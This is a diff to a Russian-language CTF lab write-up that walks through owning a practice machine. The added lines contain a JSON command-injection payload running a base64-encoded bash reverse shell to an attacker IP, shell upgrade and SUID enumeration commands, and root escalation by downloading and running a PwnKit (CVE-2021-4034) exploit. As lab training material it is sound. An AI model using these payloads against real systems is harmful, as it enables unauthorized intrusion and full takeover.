@@ -12,7 +12,7 @@
 
 ### Цель - получить три флага. Веб флаг, который встретится нам по пути, флаг пользователя и флаг root
 
-**Инструменты: nmap, bash, nano, netcat, mount, john, awk, [MyScript](https://github.com/amniz1ya1-droid/my-first-script/blob/main/README.md)** 
+**Инструменты: nmap, bash, netcat, enum4linux, hydra, burpsuite, python, wget, searchsploit** 
 
 ---
 
@@ -66,4 +66,105 @@ hydra -l rascal -P /usr/share/wordlists/rockyou.txt 10.113.169.21 -t 16 -I -V ht
 
 ![search results](images/search-button-results.jpg)
 
-Если нажать на кнопку `search` и при этом ничего не ввести, нам выдаст три файла. Но что же нам делать дальше? Давайте попробуем найти в этой строке `OS Command Injection`:
+Теперь давайте запустим `burpsuite`, и попытаемся найти там `OS Command Injection`:
+
+```bash
+burpsuite
+```
+
+---
+
+Два часа я потратил на то, чтобы получить `reverse-shell`. Два часа, вот дерьмо. Но главное я нашёл его! Я закодил свою команду на base64, и прямо в теле `"target":""` я ввёл команду, которая задекодила мой base64 и исполнила его. Вот мой финальный результат:
+
+```bash
+{"target":"\" \necho YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTIuMTY4LjEzMC4yNDQvNDQ0NCAwPiYx | base64 -d | bash\n"}
+```
+
+В этой команде мы пишем зашифрованную base64 строку *(Которая переводится как: `bash -i >& /dev/tcp/192.168.130.244/4444 0>&1`)* и после она выполняется в `bash` и отдаёт нам `reverse-shell`.
+
+Теперь, с `revesre-shell` давайте в первую очередь получим нормальный терминал:
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+И теперь, с нормальным терминалом давайте найдём первый веб флаг:
+
+```bash
+find / -name *web-flag* 2>/dev/null
+```
+
+Отлично, и теперь прочитаем его:
+
+```bash
+cat /var/www/web-flag.txt
+```
+
+Но теперь нам нужно повысить привилегии, давайте сначала будем искать нестандартные `SUID` биты:
+
+```bash
+find / -type f -perm -04000 -ls 2>/dev/null
+```
+
+![find results](images/find-results.jpg)
+
+В первую очередь в глаза бросается `pkexec`, давайте посмотрим его версию:
+
+```bash
+/usr/bin/pkexec --version
+```
+
+И его версия - **0.105**. Это золото, на этой версии есть [CVE-2021-4034](https://ine.com/blog/exploiting-pwnkit-cve-2021-4034-techniques-and-defensive-measures). Давайте попробуем получить `root`:
+
+Для начала скачиваем **CVE-2021-4034.py** с помощью searchsploit. Теперь, давайте запустим на kali сервер, с которого скачаем его:
+
+```bash
+python3 -m http.server 8000
+```
+
+И теперь скачиваем его на цели, но сначала перемещаемся в папку `/tmp`:
+
+```bash
+cd /tmp
+```
+
+```bash
+wget 192.168.130.244:8000/CVE-2021-4034.py
+```
+
+Теперь даём права на запуск:
+
+```bash
+chmod +x CVE-2021-4034.py
+```
+
+И запускаем:
+
+```bash
+/tmp/CVE-2021-4034.py
+```
+
+[whoami results](images/whoami-results.jpg)
+
+И всё, теперь у нас есть `root`. Теперь читаем второй флаг:
+
+```bash
+cat /home/fox/user-flag.txt
+```
+
+И третий флаг в `root`:
+
+```bash
+cat /root/root.txt
+```
+
+И вот чудо, создатель машинки решил заставить нас побегать в поискать `root` флага. Но он находится в `/home/rascal` прямо в файле `.dit-you-think-I-was-useless.root`. Давайте просто прочитаем его:
+
+```bash
+cat /home/rascal/.dit-you-think-I-was-useless.root
+```
+
+И в итоге мы прошли машинку
+
+
+
